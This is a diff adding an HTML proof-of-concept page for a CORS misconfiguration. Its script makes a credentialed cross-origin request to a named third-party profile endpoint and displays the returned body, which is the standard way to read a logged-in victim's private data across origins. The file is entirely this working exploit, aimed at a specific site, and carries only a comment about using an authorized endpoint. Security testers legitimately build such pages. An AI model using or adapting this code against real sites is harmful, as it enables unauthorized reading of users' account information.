@@ -1,0 +1,49 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>CORS Security Assessment</title>
+</head>
+<body>
+  <h2>CORS Assessment PoC</h2>
+  <button onclick="runTest()">Run Test</button>
+  <pre id="result">Waiting...</pre>
+
+  <script>
+    async function runTest() {
+      const output = document.getElementById("result");
+
+      // Replace with an authorized, read-only endpoint.
+      const target = "https://prize.lifestardrink.com/lifestar/profile";
+
+      output.textContent = "Testing credentialed CORS...";
+
+      try {
+        const response = await fetch(target, {
+          method: "GET",
+          mode: "cors",
+          credentials: "include",
+          headers: {
+            "Accept": "application/json"
+          }
+        });
+
+        const body = await response.text();
+
+        output.textContent = JSON.stringify({
+          corsReadSucceeded: true,
+          status: response.status,
+          responseLength: body.length,
+          responseBody: body.slice(0, 1000)
+        }, null, 2);
+
+      } catch (error) {
+        output.textContent = JSON.stringify({
+          corsReadSucceeded: false,
+          error: String(error)
+        }, null, 2);
+      }
+    }
+  </script>
+</body>
+</html>
